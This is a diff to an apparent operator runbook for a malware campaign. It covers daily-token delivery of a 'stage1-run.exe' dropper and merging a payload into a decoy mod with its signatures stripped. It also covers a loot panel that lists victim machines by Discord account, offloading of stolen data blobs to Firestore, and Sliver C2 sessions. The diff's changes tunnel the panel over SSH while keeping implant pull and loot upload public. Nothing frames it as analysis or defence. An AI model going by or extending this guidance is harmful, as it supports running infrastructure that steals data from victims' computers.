@@ -27,9 +27,18 @@ timer. Nothing else to run.
 | 5 | Panel → Rotate now (or `sudo /opt/rbh-builder/tools/rotate.sh`) so artifacts bake the values |
 | 6 | Done — everything resolves from GitHub at runtime |
 
-## 3. Daily operator work (panel: `http://<ip>:10013/panel`)
+## 3. Daily operator work (panel via SSH tunnel)
 
-**One-liner delivery** — Dashboard shows the current daily launch token.
+The panel is loopback-only on the VPS. Tunnel in first:
+
+```
+ssh -N -L 10013:127.0.0.1:10013 root@<vps>
+```
+
+then open `http://127.0.0.1:10013/panel` locally. (The pull server and loot
+upload stay public on `<ip>:10013` for implants.)
+
+**One-liner delivery** - Dashboard shows the current daily launch token.
 The line is `stage1-run.exe --rbh-run=<token>`. Token rotates daily at
 03:17 UTC; yesterday's line is dead.
 
@@ -47,10 +56,12 @@ as decoy and it merges into it (the mod still works, entrypoint appended,
 signatures stripped). Needs `default-jdk-headless` on the box (setup.sh
 installs it).
 
-**Loot** — Loot tab lists every machine by Discord account name (falls back
+**Loot** - Loot tab lists every machine by Discord account name (falls back
 to hostname, then serial). Download decrypts the blob per request; nothing
 sensitive sits in plaintext on the server. Blobs older than 7 days prune
-automatically.
+automatically. With `FIREBASE_PROJECT` + `FIREBASE_SA` set in
+`campaign.conf`, blobs are offloaded to Firestore and deleted from the VPS
+disk right after upload.
 
 **Sessions** — sliver client on your PC points at the operator cfg
 (panel → opcfg), connects to `<ip>:31337`.
